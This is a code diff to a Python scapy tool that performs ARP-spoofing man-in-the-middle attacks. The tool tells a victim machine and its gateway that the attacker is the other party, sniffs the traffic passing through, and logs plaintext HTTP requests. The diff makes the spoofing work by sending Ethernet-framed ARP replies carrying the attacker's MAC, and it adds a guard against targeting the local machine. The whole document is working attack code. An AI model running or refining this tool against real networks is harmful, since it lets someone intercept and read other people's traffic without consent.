@@ -55,7 +55,7 @@ import time
 from datetime import datetime
 from urllib.parse import parse_qs
 
-from scapy.all import ARP, TCP, Ether, Raw, get_if_hwaddr, send, sniff, srp1
+from scapy.all import ARP, TCP, Ether, Raw, get_if_hwaddr, sendp, sniff, srp1
 from scapy.arch.windows import get_windows_if_list
 
 PORT = 3000
@@ -204,20 +204,24 @@ def set_ip_forwarding(iface_name, enabled):
         return False
 
 
-def spoof(target_ip, target_mac, impersonate_ip, iface):
-    pkt = ARP(op=2, pdst=target_ip, hwdst=target_mac, psrc=impersonate_ip)
-    send(pkt, iface=iface, verbose=False)
+def spoof(target_ip, target_mac, impersonate_ip, attacker_mac, iface):
+    pkt = Ether(dst=target_mac, src=attacker_mac) / ARP(
+        op=2, pdst=target_ip, hwdst=target_mac, psrc=impersonate_ip, hwsrc=attacker_mac
+    )
+    sendp(pkt, iface=iface, verbose=False)
 
 
-def restore(target_ip, target_mac, real_ip, real_mac, iface):
-    pkt = ARP(op=2, pdst=target_ip, hwdst=target_mac, psrc=real_ip, hwsrc=real_mac)
-    send(pkt, iface=iface, count=5, verbose=False)
+def restore(target_ip, target_mac, real_ip, real_mac, attacker_mac, iface):
+    pkt = Ether(dst=target_mac, src=attacker_mac) / ARP(
+        op=2, pdst=target_ip, hwdst=target_mac, psrc=real_ip, hwsrc=real_mac
+    )
+    sendp(pkt, iface=iface, count=5, verbose=False)
 
 
-def spoof_loop(victim_ip, victim_mac, gateway_ip, gateway_mac, iface):
+def spoof_loop(victim_ip, victim_mac, gateway_ip, gateway_mac, attacker_mac, iface):
     while not stop_event.is_set():
-        spoof(victim_ip, victim_mac, gateway_ip, iface)   # tell victim: "I am the gateway"
-        spoof(gateway_ip, gateway_mac, victim_ip, iface)  # tell gateway: "I am the victim"
+        spoof(victim_ip, victim_mac, gateway_ip, attacker_mac, iface)   # tell victim: "I am the gateway"
+        spoof(gateway_ip, gateway_mac, victim_ip, attacker_mac, iface)  # tell gateway: "I am the victim"
         stop_event.wait(SPOOF_INTERVAL)
 
 
@@ -259,15 +263,15 @@ def handle_packet(pkt):
     print(f"[{ts}] plaintext HTTP: {first_line}")
 
 
-def cleanup(victim_ip, victim_mac, gateway_ip, gateway_mac, iface_name, scapy_iface, spoof_thread=None):
+def cleanup(victim_ip, victim_mac, gateway_ip, gateway_mac, attacker_mac, iface_name, scapy_iface, spoof_thread=None):
     print("\n[*] Stopping ARP spoofing and restoring real ARP mappings...")
     stop_event.set()
     if spoof_thread is not None:
         spoof_thread.join(timeout=SPOOF_INTERVAL + 2)
 
     try:
-        restore(victim_ip, victim_mac, gateway_ip, gateway_mac, scapy_iface)
-        restore(gateway_ip, gateway_mac, victim_ip, victim_mac, scapy_iface)
+        restore(victim_ip, victim_mac, gateway_ip, gateway_mac, attacker_mac, scapy_iface)
+        restore(gateway_ip, gateway_mac, victim_ip, victim_mac, attacker_mac, scapy_iface)
         time.sleep(1)
     except Exception as e:
         print(f"WARNING: failed to fully restore ARP mappings: {e}")
@@ -386,6 +390,17 @@ def main():
     print(f"    Description        : {clean_text(selected.get('description'))}")
     print(f"    IPv4 address(es)   : {', '.join(iface_ips) if iface_ips else '(none found)'}")
 
+    try:
+        victim_addr = ipaddress.IPv4Address(args.victim_ip)
+    except ValueError:
+        victim_addr = None
+    if victim_addr is not None and victim_addr in iface_ipv4s(selected):
+        print(
+            "ERROR: Victim IP matches this machine's own IP — ARP spoofing requires a "
+            "SEPARATE physical device as the victim, not this machine itself."
+        )
+        sys.exit(1)
+
     if args.dry_run:
         dry_run(selected, args.victim_ip, args.gateway_ip)
         return
@@ -429,7 +444,7 @@ def main():
 
         spoof_thread = threading.Thread(
             target=spoof_loop,
-            args=(args.victim_ip, victim_mac, args.gateway_ip, gateway_mac, scapy_iface),
+            args=(args.victim_ip, victim_mac, args.gateway_ip, gateway_mac, my_mac, scapy_iface),
             daemon=True,
         )
         spoof_thread.start()
@@ -442,7 +457,7 @@ def main():
     except KeyboardInterrupt:
         pass
     finally:
-        cleanup(args.victim_ip, victim_mac, args.gateway_ip, gateway_mac, iface_name, scapy_iface, spoof_thread)
+        cleanup(args.victim_ip, victim_mac, args.gateway_ip, gateway_mac, my_mac, iface_name, scapy_iface, spoof_thread)
 
 
 if __name__ == "__main__":
